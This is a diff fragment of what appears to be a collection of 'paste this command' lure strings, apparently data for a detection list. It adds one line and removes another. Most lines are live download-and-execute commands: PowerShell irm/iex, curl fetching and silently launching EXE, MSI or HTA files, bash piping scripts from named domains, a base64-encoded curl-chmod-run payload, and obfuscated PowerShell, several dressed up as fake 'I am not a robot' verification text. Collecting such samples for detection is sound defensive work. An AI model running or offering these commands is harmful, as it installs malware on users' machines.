@@ -11,6 +11,7 @@ IRM <URL> | IEX
 IRM <URL>\"h\"/wiktor1992kl/sds37465-df459-kcne8xhf-ajdf55/ea25409061fa | IEX
 $p=\"$env:APPDATA\\uni2\\Beautifull.exe\"; New-Item (Split-Path $p) -ItemType Directory -Force | Out-Null; curl.exe -fsL -o \"$p\" \"<URL>\"; if (Test-Path $p) { Start-Process $p }; exit
 $f=\"$env:TEMP\\$([guid]::NewGuid().ToString('N').Substring(0,10)).msi\";iwr \"<URL>\" -OutFile $f -UseBasicParsing;cmd /c msiexec /i $f /qn;exit
+forfiles /m explorer.exe /p %SystemRoot% /c \"cmd /c pushd %TEMP% && curl --silent --output pleiscour.hta <URL> && start pleiscour.hta\"
 (irm '<URL>' -UserAgent 'WUA/<WUA_ID>' -Headers @{'X-WUA'='<WUA_ID>'})|iex
 /bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL '9g4ne06u.hurricanewoodwork.com/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282
 /bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL 'hy09jzch.bulanimlek.fun/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282
@@ -39,7 +40,6 @@ cmd /c cd\\Users\\Public&\"C:\\Program Files (x86)\\Microsoft\\Edge\\Application
 cmd /c cd\\Users\\Public&\"C:\\Program Files (x86)\\Microsoft\\Edge\\Application\\msedge.exe\" --hea^dless --dump-do^m <URL>>wy7&f^indstr /c:\"$bu9brrny=1\" wy7>zuo.ps1&type zuo.ps1|power^shell -
 cmd /c start /min powershell -NoProfile -WindowStyle Hidden \"iwr '<URL>' | iex\" # I am not a robot: Cloudflare Verification ID: 5FZ-41P
 echo \"Y3VybCAtcyAtbyAvdG1wL2Nocm9tZSBodHRwOi8vODUuMTkzLjY4LjI0NC9kL3U0NzU3NjQ5MDsgY2htb2QgK3ggL3RtcC9jaHJvbWU7IC90bXAvY2hyb21lID4gL2Rldi9udWxsIDI+JjEgJiBkaXNvd24=\" | base64 -d | bash ; curl -fsS '<URL>' >/dev/null
-forfiles /m explorer.exe /p %SystemRoot% /c \"cmd /c pushd %TEMP% && curl --silent --output pleiscour.hta <URL> && start pleiscour.hta\"
 powershell \"&{&{filter _jdvx{&($($l='';(73, 110, 118, 111, 107, 101, 45, 69, 120, 112, 114, 101, 115, 115, 105, 111, 110)|%{$l=$l+[char]$_};$l)) $_}; $($ve={.('i'+'r'+'m') ('Xcn3usb.com/u7UYX'-replace'^X|X$','')}; $h={& $ve}; & $h)|_jdvx}}\"
 powershell \"Write-Host(&{iex(irm(('elxx'+'vvx')+('.x'+'yz/i')))})2>$null\" # Security check ✔️ I'm not a robot Verification ID: 317932
 powershell -ExecutionPolicy Bypass -w hidden -c \\\"IEX (New-Object Net.WebClient).DownloadString('<URL>')\\\"\",
